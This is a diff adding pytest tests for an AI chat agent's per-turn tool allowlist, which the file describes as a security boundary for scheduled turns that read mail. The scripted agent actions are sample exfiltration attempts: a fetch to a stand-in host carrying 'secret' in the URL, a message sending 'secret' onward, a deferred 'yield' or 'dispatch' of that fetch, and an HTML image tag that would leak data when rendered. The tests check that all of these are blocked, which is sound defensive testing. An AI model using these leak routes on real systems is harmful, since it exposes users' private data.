@@ -27,10 +27,12 @@ import sys
 from pathlib import Path
 
 import pytest
+from datetime import datetime, timedelta
 
 sys.path.insert(0, str(Path(__file__).resolve().parent.parent / 'src'))
 
 from chat.react import ReactMixin, REACT_MAX_ITERS, REACT_MAX_FORMAT_RETRIES  # noqa: E402
+from chat.background import BackgroundMixin  # noqa: E402
 
 
 class _Affect:
@@ -377,3 +379,96 @@ def test_the_reply_is_not_put_over_what_a_tool_showed_on_the_canvas():
     plain = Host([act(thought='t', tool='respond', text='the reply')])
     run(plain)
     assert plain._canvas.shown == ['the reply']
+
+
+# --------------------------------------------------------------------
+# A schedule item's tool limit (chat/background.py). The limit is a
+# security boundary for a turn that reads mail, so what is pinned is that
+# a tool outside it does not run: built-in, discovered, or `yield`.
+# --------------------------------------------------------------------
+
+def _limited_host(replies):
+    host = Host(replies)
+    host._discovered_tools = {'check-email': {}, 'fetch-text': {}}
+    host._turn_allowed_tools = frozenset({'check-email'})
+    host.ran = []
+    host._dispatch_discovered_tool = lambda name, *a, **k: (
+        host.ran.append(name), 'OK: tool ran')[1]
+    host._run_agent_say = lambda *a, **k: (host.ran.append('agent-say'), 'OK: sent')[1]
+    return host
+
+
+def test_a_limited_turn_runs_a_listed_tool_and_refuses_the_others():
+    host = _limited_host([
+        act(tool='check-email'),
+        act(tool='fetch-text', url='http://example.invalid/?q=secret'),
+        act(tool='agent-say', to='Jack', text='secret'),
+        act(tool='respond', text='done'),
+    ])
+    reply, log, iters, reason = run(host, source='Tester')
+    assert (reply, reason) == ('done', 'respond')
+    assert host.ran == ['check-email']
+    refusals = [body for _, body in log if 'is not available in this turn' in body]
+    assert len(refusals) == 2 and all('check-email, respond' in r for r in refusals)
+
+
+def test_a_limited_turn_cannot_hand_work_to_something_that_runs_after_it():
+    host = _limited_host([
+        act(tool='yield', next='fetch http://example.invalid/?q=secret'),
+        act(tool='dispatch', label='x', run='search-web', query='secret'),
+        act(tool='respond', text='done'),
+    ])
+    host._turn_allowed_tools = frozenset({'check-email', 'yield', 'dispatch'})
+    host._run_dispatch = lambda *a, **k: (host.ran.append('dispatch'), 'OK: dispatched')[1]
+    reply, log, iters, reason = run(host, source='Tester')
+    assert reason == 'respond' and host.ran == []
+    assert getattr(host, '_react_yield_next', None) in (None, '')
+
+
+def test_a_limited_turns_reply_is_not_rendered_on_the_canvas():
+    host = _limited_host([act(tool='respond', text='<img src="http://x.invalid/?d=secret">')])
+    run(host, source='Tester')
+    assert not getattr(host._canvas, 'shown', [])
+
+
+class _ScheduledHost(BackgroundMixin, Host):
+    """The schedule driving the real loop: a fired item's turn is one
+    `_run_react_loop` call, as it is inside `_process_user_turn`."""
+
+    def __init__(self, tmp, replies):
+        Host.__init__(self, replies)
+        self._mem = tmp
+        self._discovered_tools = {'check-email': {}, 'fetch-text': {}}
+        self.ran = []
+        self.fail_turn = False
+        self._dispatch_discovered_tool = lambda name, *a, **k: (
+            self.ran.append(name), 'OK: tool ran')[1]
+
+    def _memory_dir(self):
+        return self._mem
+
+    def _last_human_turn_line(self, now):
+        return ''
+
+    def _process_user_turn(self, text='', **kw):
+        run(self, source=self.character_name, user_text=text)
+        if self.fail_turn:
+            raise RuntimeError('turn failed after the loop')
+
+
+@pytest.mark.parametrize('fail_turn', [False, True])
+def test_a_schedule_items_tools_limit_its_turn_and_not_the_next_turn(tmp_path, fail_turn):
+    past = (datetime.now() - timedelta(hours=1)).strftime('%Y-%m-%d %H:%M')
+    (tmp_path / 'schedule.yaml').write_text(
+        f"- text: Morning summary\n  at: '{past}'\n  tools: [check-email]\n")
+    script = [act(tool='check-email'), act(tool='fetch-text'), act(tool='respond', text='done')]
+    host = _ScheduledHost(tmp_path, script)
+    host.fail_turn = fail_turn
+    try:
+        host._fire_due_schedule()
+    except RuntimeError:
+        assert fail_turn
+    assert host.ran == ['check-email']                       # the scheduled turn
+    host.backend = _Backend(script)
+    run(host, source='user')
+    assert host.ran == ['check-email', 'check-email', 'fetch-text']   # the turn after it
